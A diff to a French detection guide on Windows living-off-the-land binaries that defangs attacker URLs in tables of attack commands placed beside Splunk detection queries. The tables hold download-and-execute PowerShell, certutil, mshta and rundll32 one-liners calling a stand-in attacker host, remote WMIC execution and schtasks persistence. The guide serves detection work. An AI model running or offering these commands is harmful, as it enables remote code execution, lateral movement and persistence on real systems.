@@ -18,9 +18,9 @@ Scripts en mémoire sans fichier, téléchargements, automatisation, contourneme
 
 | Commande | Ce qu'elle fait |
 | --- | --- |
-| `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "IEX (New-Object System.Net.WebClient).DownloadString('http://attacker.example/payload.ps1')"` | Télécharge un script et l'exécute aussitôt en mémoire (`IEX` + `DownloadString`), sans rien écrire sur le disque. |
+| `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "IEX (New-Object System.Net.WebClient).DownloadString('hxxp[://]attacker[.]example/payload.ps1')"` | Télécharge un script et l'exécute aussitôt en mémoire (`IEX` + `DownloadString`), sans rien écrire sur le disque. |
 | `powershell -NoP -NonI -W Hidden -EncodedCommand SQBn...Base64...` | Cache la commande en Base64 : un humain ou un filtre simple ne voit pas l'intention. |
-| `powershell -NoP -NonI -Command "Invoke-WebRequest 'http://attacker.example/file.exe' -OutFile 'C:\Users\Public\updater.exe'; Start-Process 'C:\Users\Public\updater.exe'"` | Télécharge un exécutable puis le lance. |
+| `powershell -NoP -NonI -Command "Invoke-WebRequest 'hxxp[://]attacker[.]example/file.exe' -OutFile 'C:\Users\Public\updater.exe'; Start-Process 'C:\Users\Public\updater.exe'"` | Télécharge un exécutable puis le lance. |
 
 ```spl title="PowerShell : téléchargement, exécution en mémoire, commande encodée"
 index=wineventlog OR index=sysmon (EventCode=4688 OR EventCode=1 OR EventCode=4104)
@@ -34,7 +34,7 @@ Exécuter des commandes ou créer des processus en local ou à distance, interro
 
 | Commande | Ce qu'elle fait |
 | --- | --- |
-| `wmic /node:TARGETHOST process call create "powershell -NoP -Command IEX(New-Object Net.WebClient).DownloadString('http://attacker.example/payload.ps1')"` | Crée sur une machine distante un processus PowerShell qui télécharge et exécute un script : WMIC sert de lanceur à distance. |
+| `wmic /node:TARGETHOST process call create "powershell -NoP -Command IEX(New-Object Net.WebClient).DownloadString('hxxp[://]attacker[.]example/payload.ps1')"` | Crée sur une machine distante un processus PowerShell qui télécharge et exécute un script : WMIC sert de lanceur à distance. |
 | `wmic /node:TARGETHOST process get name,commandline` | Liste les processus et lignes de commande d'une machine distante : reconnaissance. |
 | `wmic process call create "notepad.exe" /hidden` | Crée un processus local en tentant de le rendre moins visible. |
 
@@ -50,7 +50,7 @@ Prévu pour gérer les certificats ; sait aussi télécharger et encoder ou déc
 
 | Commande | Ce qu'elle fait |
 | --- | --- |
-| `certutil -urlcache -split -f "http://attacker.example/payload.exe" C:\Users\Public\payload.exe` | Télécharge un fichier et l'écrit sur le disque. |
+| `certutil -urlcache -split -f "hxxp[://]attacker[.]example/payload.exe" C:\Users\Public\payload.exe` | Télécharge un fichier et l'écrit sur le disque. |
 | `certutil -decode C:\Users\Public\encoded.b64 C:\Users\Public\decoded.exe` | Reconstruit un exécutable transporté sous forme de texte Base64. |
 | `certutil -encode C:\Users\Public\payload.exe C:\Users\Public\payload.b64` | Encode un exécutable en Base64 pour le masquer pendant le transfert. |
 
@@ -67,7 +67,7 @@ Exécute des applications HTML (HTA), qui contiennent du VBScript ou du JavaScri
 
 | Commande | Ce qu'elle fait |
 | --- | --- |
-| `mshta "http://attacker.example/payload.hta"` | Charge un HTA depuis un serveur distant et l'exécute. |
+| `mshta "hxxp[://]attacker[.]example/payload.hta"` | Charge un HTA depuis un serveur distant et l'exécute. |
 | `mshta "javascript:var s=new ActiveXObject('WScript.Shell');s.Run('powershell -NoP -NonI -W Hidden -Command "Start-Process calc.exe"');close();"` | Script en ligne qui lance PowerShell, sans fichier intermédiaire. |
 | `mshta "C:\Users\Public\malicious.hta"` | Exécute un HTA local, reçu en pièce jointe ou déposé sur un partage. |
 
@@ -83,7 +83,7 @@ Exécute une fonction exportée d'une DLL.
 | Commande | Ce qu'elle fait |
 | --- | --- |
 | `rundll32.exe C:\Users\Public\backdoor.dll,Start` | Charge une DLL et appelle sa fonction `Start`. |
-| `rundll32.exe url.dll,FileProtocolHandler "http://attacker.example/update.html"` | Fait traiter une URL distante par le gestionnaire du système, qui peut amorcer la suite. |
+| `rundll32.exe url.dll,FileProtocolHandler "hxxp[://]attacker[.]example/update.html"` | Fait traiter une URL distante par le gestionnaire du système, qui peut amorcer la suite. |
 | `rundll32.exe C:\Windows\Temp\loader.dll,Run` | Appelle une fonction d'une DLL déposée dans un dossier accessible en écriture : chargeur ou shellcode. |
 
 ```spl title="rundll32 : DLL dans un dossier inscriptible, URL distante"
@@ -97,7 +97,7 @@ Persistance au démarrage, à la connexion ou à intervalle régulier, ou relanc
 
 | Commande | Ce qu'elle fait |
 | --- | --- |
-| `schtasks /Create /SC ONLOGON /TN "WindowsUpdate" /TR "powershell -NoP -NonI -Exec Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('http://attacker.example/ps1')\""` | À chaque connexion, PowerShell télécharge et exécute un script distant. |
+| `schtasks /Create /SC ONLOGON /TN "WindowsUpdate" /TR "powershell -NoP -NonI -Exec Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('hxxp[://]attacker[.]example/ps1')\""` | À chaque connexion, PowerShell télécharge et exécute un script distant. |
 | `schtasks /Create /SC DAILY /TN "DailyJob" /TR "C:\Users\Public\encrypt.ps1" /ST 00:05` | Lance un script local chaque jour à 00:05 : chiffrement ou collecte répétés. |
 | `schtasks /Run /TN "WindowsUpdate"` | Lance la tâche immédiatement. |
 
